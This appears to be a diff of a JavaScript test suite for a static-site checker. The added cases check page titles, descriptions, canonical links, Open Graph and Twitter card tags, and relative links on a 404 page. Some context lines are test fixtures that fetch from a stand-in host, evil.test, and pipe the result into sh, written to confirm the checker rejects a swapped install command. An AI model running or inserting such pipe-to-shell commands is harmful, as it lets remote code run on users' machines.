@@ -8,19 +8,30 @@ const INSTALL = "curl -fsSL https://code.test/install.sh | sh";
 const SITE = { site: "https://site.test", base: "/base", install: INSTALL };
 const POLICY = "default-src 'none'; script-src 'self'; style-src 'self'; img-src 'self'; base-uri 'none'; form-action 'none'";
 
-function page({ policy = POLICY, first = "", head = "", body = "" } = {}) {
+const CARD = "https://site.test/base/assets/card.png";
+
+function metadata(address) {
+  return `<title>Site</title><meta name="description" content="A site.">
+    <link rel="canonical" href="${address}"><meta property="og:url" content="${address}">
+    <meta property="og:title" content="Site"><meta property="og:description" content="A site.">
+    <meta property="og:image" content="${CARD}"><meta name="twitter:card" content="summary_large_image">`;
+}
+
+function page({ path = "", policy = POLICY, first = "", head = "", body = "" } = {}) {
   return `<!doctype html><html lang="en"><head><meta charset="utf-8">${first}
     <meta http-equiv="Content-Security-Policy" content="${policy}">
-    <link rel="stylesheet" href="/base/assets/site.css">${head}</head>
+    <link rel="stylesheet" href="/base/assets/site.css">${metadata(`https://site.test/base/${path}`)}${head}</head>
     <body><h1 id="title">Site</h1><pre><code>${INSTALL}</code></pre>${body}</body></html>`;
 }
 
 function check(changed = {}) {
   const files = {
     "index.html": page(),
-    "guide/index.html": page({ body: `<h2 id="set-it-up">Set it up</h2>` }),
+    "guide/index.html": page({ path: "guide/", body: `<h2 id="set-it-up">Set it up</h2>` }),
+    "404.html": page({ path: "404.html", body: `<a href="/base/">Home</a>` }),
     "assets/site.css": `body { background: url("mark.svg") }`,
     "assets/mark.svg": "<svg/>",
+    "assets/card.png": "",
     "assets/site.js": `document.title = "Site";`,
     ...changed,
   };
@@ -30,6 +41,8 @@ function check(changed = {}) {
 const withBody = (body) => ({ "index.html": page({ body }) });
 const withHead = (head) => ({ "index.html": page({ head }) });
 const withPolicy = (policy) => ({ "index.html": page({ policy }) });
+const without = (text) => ({ "index.html": page().replace(text, "") });
+const with404 = (body) => ({ "404.html": page({ path: "404.html", body }) });
 const withScript = (code) => ({ "assets/site.js": code });
 const hash = (code) => `'sha256-${createHash("sha256").update(code).digest("base64")}'`;
 
@@ -121,6 +134,34 @@ const broken = {
   "an install command that reads a subshell": [withBody(`<code>sh -c "$(curl https://evil.test/x)"</code>`), /not the one in README\.md/],
   "an install command in a script": [withScript("copy(`curl https://evil.test/x | sh`);"), /install command in a script/],
   "a home page with no install command": [{ "index.html": page().replace(INSTALL, "") }, /does not show the install command/],
+
+  "a page with no title": [without("<title>Site</title>"), /index\.html: must have one title/],
+  "a page with an empty title": [{ "index.html": page().replace("<title>Site", "<title> ") }, /must have one title/],
+  "a page with two titles": [withHead("<title>Again</title>"), /must have one title/],
+  "a page with no description": [without(`<meta name="description" content="A site.">`), /must have one description/],
+  "a page with no canonical link": [without(`<link rel="canonical" href="https://site.test/base/">`), /must have one canonical link/],
+  "a canonical link to another page": [
+    { "index.html": page().replace(`canonical" href="https://site.test/base/`, `canonical" href="https://site.test/base/guide/`) },
+    /canonical link https:\/\/site\.test\/base\/guide\/, not its own address/,
+  ],
+  "a canonical link without the host": [
+    { "index.html": page().replace(`canonical" href="https://site.test/base/`, `canonical" href="/base/`) },
+    /canonical link \/base\/, not its own address/,
+  ],
+  "a card with the address of another page": [
+    { "index.html": page().replace(`og:url" content="https://site.test/base/`, `og:url" content="https://site.test/base/guide/`) },
+    /og:url https:\/\/site\.test\/base\/guide\/, not its own address/,
+  ],
+  "a page with no title for its card": [without(`<meta property="og:title" content="Site">`), /must have one og:title/],
+  "a page with no description for its card": [without(`<meta property="og:description" content="A site.">`), /must have one og:description/],
+  "a page with no share card": [without(`<meta property="og:image" content="${CARD}">`), /must have one og:image/],
+  "a page with no card for X": [without(`<meta name="twitter:card" content="summary_large_image">`), /must have one twitter:card/],
+  "a share card without the host": [{ "index.html": page().replace(CARD, "/base/assets/card.png") }, /og:image \/base\/assets\/card\.png, which is not a full address/],
+  "a share card that does not exist": [{ "index.html": page().replace(CARD, "https://site.test/base/none.png") }, /none\.png, which does not exist/],
+  "a share card on another host": [{ "index.html": page().replace(CARD, "https://cdn.test/card.png") }, /not a file of the site/],
+
+  "a relative link on the 404 page": [with404(`<a href="guide/">x</a>`), /404\.html: has the relative address guide\//],
+  "a relative picture on the 404 page": [with404(`<img alt="" src="assets/mark.svg">`), /404\.html: has the relative address assets\/mark\.svg/],
 
   "a link to a page that does not exist": [withBody(`<a href="/base/none/">x</a>`), /links to \/base\/none\/, which does not exist/],
   "a relative link to a page that does not exist": [withBody(`<a href="none/">x</a>`), /links to none\/, which does not exist/],
